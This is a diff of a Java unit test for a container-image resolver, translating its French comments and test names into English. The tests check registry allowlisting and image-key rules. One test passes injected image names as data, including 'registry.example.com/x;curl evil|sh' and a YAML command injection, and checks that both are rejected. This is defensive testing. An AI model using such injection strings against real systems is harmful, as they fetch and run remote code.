@@ -24,13 +24,13 @@ import static org.assertj.core.api.Assertions.assertThat;
 import static org.assertj.core.api.Assertions.assertThatThrownBy;
 
 /**
- * La table type → image, et ses trois règles : le défaut Harbor, le {@code docker_image}
- * explicite qui gagne, et le 501 pour un type sans image — jamais un pull Docker Hub.
+ * The type → image table, and its three rules: the Harbor default, the explicit {@code docker_image}
+ * that wins, and the 501 for a type without an image — never a Docker Hub pull.
  */
 class RuntimeImageResolverTest {
 
     @Test
-    @DisplayName("sans docker_image, un job python prend l'image de runtime configurée")
+    @DisplayName("without docker_image, a python job takes the configured runtime image")
     void aPythonJobTakesTheConfiguredImage() {
         assertThat(TestRuntimeImages.resolver().resolve(job(new PythonOptions())))
                 .isEqualTo("registry.example.com/graal-runtime/python:3.11");
@@ -41,7 +41,7 @@ class RuntimeImageResolverTest {
     }
 
     @Test
-    @DisplayName("la configuration l'emporte sur le défaut (surcharge k3d, autre registre)")
+    @DisplayName("the configuration wins over the default (k3d override, another registry)")
     void theConfigurationWins() {
         RuntimeImageResolver resolver = TestRuntimeImages.of(Map.of(
                 RuntimeImageResolver.PYTHON, "graal-runtime-python:local",
@@ -52,7 +52,7 @@ class RuntimeImageResolverTest {
     }
 
     @Test
-    @DisplayName("un docker_image explicite dans le job gagne — c'est un champ du contrat")
+    @DisplayName("an explicit docker_image in the job wins — it is a field of the contract")
     void anExplicitDockerImageWins() {
         PythonOptions options = new PythonOptions();
         options.setDockerImage("registry.example.com/graal/mon-image:1.0");
@@ -62,7 +62,7 @@ class RuntimeImageResolverTest {
     }
 
     @Test
-    @DisplayName("R0.5 : un docker_image hors des registres autorisés (docker.io/evil) est refusé en 400")
+    @DisplayName("R0.5: a docker_image outside the allowed registries (docker.io/evil) is refused with 400")
     void anExplicitDockerImageFromAnotherRegistryIsRefused() {
         PythonOptions options = new PythonOptions();
         options.setDockerImage("docker.io/evil");
@@ -71,8 +71,8 @@ class RuntimeImageResolverTest {
                 .isInstanceOfSatisfying(graal.systems.core.InternalException.class,
                         e -> assertThat(e.getError().getCode()).isEqualTo("IMAGE_REGISTRY_NOT_ALLOWED"));
 
-        // Revue du 2026-09-29 : un préfixe autorisé suivi d'une injection shell (flink/spark .run.sh)
-        // ou YAML (pod.yaml, dask) ne passe plus.
+        // Review of 2026-09-29: an allowed prefix followed by a shell injection (flink/spark .run.sh)
+        // or a YAML one (pod.yaml, dask) no longer passes.
         for (String injected : new String[]{"registry.example.com/x;curl evil|sh",
                 "registry.example.com/x\n  command: [sh]"}) {
             options.setDockerImage(injected);
@@ -81,14 +81,14 @@ class RuntimeImageResolverTest {
                             e -> assertThat(e.getError().getCode()).isEqualTo("INVALID_IMAGE"));
         }
 
-        // Un faux-ami de préfixe ne passe pas non plus.
+        // A false friend of a prefix does not pass either.
         options.setDockerImage("registry.example.com.evil.example/x:1");
         assertThatThrownBy(() -> TestRuntimeImages.resolver().resolve(job(options)))
                 .isInstanceOf(graal.systems.core.InternalException.class);
     }
 
     @Test
-    @DisplayName("R0.5 : la liste blanche est configurable (graal.runtime.allowed-registries)")
+    @DisplayName("R0.5: the allowlist is configurable (graal.runtime.allowed-registries)")
     void theAllowlistIsConfigurable() {
         PythonOptions options = new PythonOptions();
         options.setDockerImage("registry.example/team/img:1");
@@ -100,7 +100,7 @@ class RuntimeImageResolverTest {
     }
 
     @Test
-    @DisplayName("DP-1 : sans configuration, AUCUNE image (501 par type) et AUCUN registre admis pour un docker_image")
+    @DisplayName("DP-1: without configuration, NO image (501 per type) and NO registry accepted for a docker_image")
     void withoutConfigurationThereIsNoImageAndNoRegistry() {
         RuntimeImageResolver empty = RuntimeImageResolver.empty();
         for (String name : new String[]{RuntimeImageResolver.PYTHON, RuntimeImageResolver.SPARK, RuntimeImageResolver.BASH,
@@ -116,7 +116,7 @@ class RuntimeImageResolverTest {
     }
 
     @Test
-    @DisplayName("un type sans image configurée répond 501 feature_disabled, pas Docker Hub")
+    @DisplayName("a type with no configured image answers 501 feature_disabled, not Docker Hub")
     void anUnknownTypeIsAFeatureDisabled() {
         assertThatThrownBy(() -> TestRuntimeImages.resolver().resolve(job(new TensorflowOptions())))
                 .isInstanceOf(FeatureDisabledException.class)
@@ -127,7 +127,7 @@ class RuntimeImageResolverTest {
     }
 
     @Test
-    @DisplayName("beam (§3.22) : pilote Java sur beam-java, Python sur beam-python ; TaskManagers flink-beam, absente : 501")
+    @DisplayName("beam (§3.22): Java driver on beam-java, Python on beam-python; TaskManagers flink-beam, missing: 501")
     void beamPythonTakesBeamPythonAndFlinkBeam() {
         RuntimeImageResolver resolver = TestRuntimeImages.of(Map.of(
                 "beam-java", "registry.example.com/graal-runtime/beam-java:abc",
@@ -148,7 +148,7 @@ class RuntimeImageResolverTest {
     }
 
     @Test
-    @DisplayName("F4.3 : un job gpu prend la clé <type>-gpu, jamais un suffixe collé à l'image CPU ; absente : 501")
+    @DisplayName("F4.3: a gpu job takes the key <type>-gpu, never a suffix stuck to the CPU image; missing: 501")
     void aGpuJobUsesItsGpuKey() {
         graal.systems.system.PytorchOptions options = new graal.systems.system.PytorchOptions();
         options.setGpu(true);
@@ -164,7 +164,7 @@ class RuntimeImageResolverTest {
         PythonOptions python = new PythonOptions();
         python.setGpu(true);
         python.setDockerImage("registry.example.com/graal/mon-image:1");
-        assertThat(resolver.resolve(job(python))).as("image explicite : telle quelle").isEqualTo("registry.example.com/graal/mon-image:1");
+        assertThat(resolver.resolve(job(python))).as("explicit image: as is").isEqualTo("registry.example.com/graal/mon-image:1");
     }
 
     private static Job job(graal.systems.system.Options options) {
